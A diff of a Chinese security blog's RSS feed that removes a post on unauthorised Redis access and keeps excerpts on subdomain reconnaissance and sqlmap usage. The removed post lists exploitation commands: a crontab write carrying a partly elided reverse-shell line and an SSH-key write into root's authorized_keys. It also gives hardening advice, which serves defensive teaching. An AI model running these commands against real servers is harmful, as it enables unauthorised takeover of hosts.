@@ -1048,33 +1048,7 @@
 &lt;/ol&gt;
 &lt;h2 id="标准流水线"&gt;标准流水线
 &lt;/h2&gt;&lt;p&gt;&lt;code&gt;OneForAll&lt;/code&gt;（收全）→ &lt;code&gt;httpx&lt;/code&gt;（验证存活）→ &lt;code&gt;nuclei&lt;/code&gt;（打已知漏洞）→ &lt;code&gt;ARL&lt;/code&gt;（入库持续监控）。&lt;/p&gt;
-&lt;p&gt;中间那一步不能省：OneForAll 的&amp;quot;存活&amp;quot;是 DNS 层存活，不代表 HTTP 能打开。&lt;/p&gt;</description></item><item><title>Redis未授权访问原理与防御</title><link>https://www.souljian.cn/p/751088136/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088136/</guid><description>&lt;h2 id="一redis-未授权利用链"&gt;一、Redis 未授权利用链
-&lt;/h2&gt;&lt;img src="https://www.souljian.cn/img/redis-unauth-chain.svg" alt="Redis 未授权访问到 GetShell" /&gt;
-&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① 发现 Redis → ② 确认未授权 → ③ 写 Crontab → ④ 写 SSH 密钥 → ⑤ 写 WebShell → ⑥ 提权&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="二利用步骤"&gt;二、利用步骤
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 1&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 确认未授权&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 2&lt;/span&gt;&lt;span class="cl"&gt;redis-cli -h target
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 3&lt;/span&gt;&lt;span class="cl"&gt;PING → PONG（未授权）
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 4&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 5&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 写 Crontab&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 6&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="nb"&gt;set&lt;/span&gt; msg &lt;span class="s2"&gt;&amp;#34;\n* * * * * /bin/bash -c &amp;#39;bash -i ...&amp;#39;&amp;#34;&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 7&lt;/span&gt;&lt;span class="cl"&gt;config &lt;span class="nb"&gt;set&lt;/span&gt; dir /var/spool/cron/crontabs
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 8&lt;/span&gt;&lt;span class="cl"&gt;config &lt;span class="nb"&gt;set&lt;/span&gt; dbfilename root
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 9&lt;/span&gt;&lt;span class="cl"&gt;save
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;10&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;11&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 写 SSH 密钥&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;12&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="nb"&gt;set&lt;/span&gt; sshkey &lt;span class="s2"&gt;&amp;#34;ssh-rsa AAAA...&amp;#34;&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;13&lt;/span&gt;&lt;span class="cl"&gt;config &lt;span class="nb"&gt;set&lt;/span&gt; dir /root/.ssh
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;14&lt;/span&gt;&lt;span class="cl"&gt;config &lt;span class="nb"&gt;set&lt;/span&gt; dbfilename authorized_keys
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;15&lt;/span&gt;&lt;span class="cl"&gt;save&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="三防御加固"&gt;三、防御加固
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;requirepass 设置强密码
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;rename-command CONFIG &amp;#34;&amp;#34;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;bind 127.0.0.1（禁止公网）
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;Redis 以低权限用户运行
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;升级到 Redis 6+（ACL 支持）&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="四小结"&gt;四、小结
-&lt;/h2&gt;&lt;p&gt;Redis 未授权 = 服务器 GetShell。防御核心是&lt;strong&gt;设置密码 + 禁止公网 + 最小权限用户&lt;/strong&gt;。&lt;/p&gt;</description></item><item><title>sqlmap 怎么用：从判点到拖库的完整命令清单</title><link>https://www.souljian.cn/p/751088215/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088215/</guid><description>&lt;p&gt;sqlmap 的价值是把&amp;quot;判点—枚举—取数&amp;quot;这三步机械劳动自动化，但它不会替你做&lt;strong&gt;判断&lt;/strong&gt;：参数值不值得测、回显是真是假、能不能碰（授权边界）。&lt;/p&gt;
+&lt;p&gt;中间那一步不能省：OneForAll 的&amp;quot;存活&amp;quot;是 DNS 层存活，不代表 HTTP 能打开。&lt;/p&gt;</description></item><item><title>sqlmap 怎么用：从判点到拖库的完整命令清单</title><link>https://www.souljian.cn/p/751088215/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088215/</guid><description>&lt;p&gt;sqlmap 的价值是把&amp;quot;判点—枚举—取数&amp;quot;这三步机械劳动自动化，但它不会替你做&lt;strong&gt;判断&lt;/strong&gt;：参数值不值得测、回显是真是假、能不能碰（授权边界）。&lt;/p&gt;
 &lt;p&gt;用它的正确姿势是：手工确认有戏 → 交给 sqlmap 跑，而不是 &lt;code&gt;-u&lt;/code&gt; 一扔等结果。&lt;/p&gt;
 &lt;blockquote&gt;
 &lt;p&gt;只想查参数、不想读流程？直接看《&lt;a class="link" href="https://www.souljian.cn/p/751088121/" &gt;sqlmap 参数速查表&lt;/a&gt;》，一页列完所有常用选项。&lt;/p&gt;
